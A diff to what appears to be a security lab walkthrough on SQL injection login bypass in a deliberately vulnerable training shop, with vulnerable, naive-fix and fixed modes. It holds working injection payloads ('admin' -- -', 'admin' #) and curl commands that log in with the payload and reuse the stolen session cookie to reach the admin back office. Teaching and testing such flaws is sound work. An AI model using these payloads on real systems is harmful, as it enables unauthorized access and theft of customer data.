@@ -32,13 +32,22 @@ sign in:
 admin' -- -
 ```
 
-The shop greets you as `admin (admin)`. The trace strip below shows the query it ran, with your
-input inside it.
+The shop takes you straight into its **back office**: "Welcome back, admin", the revenue, every
+order and, under *Customers*, every customer's email address. The address bar shows you're now on
+`…/admin`. The trace strip below shows the query the shop ran, with your input inside it.
 
-**2. The same attack from the attacker box.** No browser needed: one request is enough.
+**2. The same attack from the attacker box.** No browser needed. First, send the login with the
+payload and keep the session cookie the shop hands back:
 
 ```attacker-terminal
-curl -s -X POST http://shop:3000/v/sqli-auth-bypass/vulnerable/login --data-urlencode "username=admin' -- -" -d password=x | grep -o 'Signed in as [^<]*'
+curl -s -c shop.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/sqli-auth-bypass/vulnerable/login --data-urlencode "username=admin' -- -" -d password=x
+```
+
+`303 -> …/admin`: the shop redirects you to its back office, the way it does for a real admin.
+Now use the stolen session to open it:
+
+```attacker-terminal
+curl -s -b shop.jar http://shop:3000/v/sqli-auth-bypass/vulnerable/admin | grep -o 'Welcome back, [^<]*'
 ```
 
 **3. Naive fix.** Switch to *Naive fix* (press `2`) and try the first payload again: the shop now
@@ -49,7 +58,7 @@ another comment syntax, though:
 admin' #
 ```
 
-Signed in as `admin` again.
+You're in the back office again.
 
 **4. Fixed.** Switch to *Fixed* (press `3`) and try both payloads. Each one is now just a strange
 username that doesn't exist. The trace shows a query that never changes, with your input listed
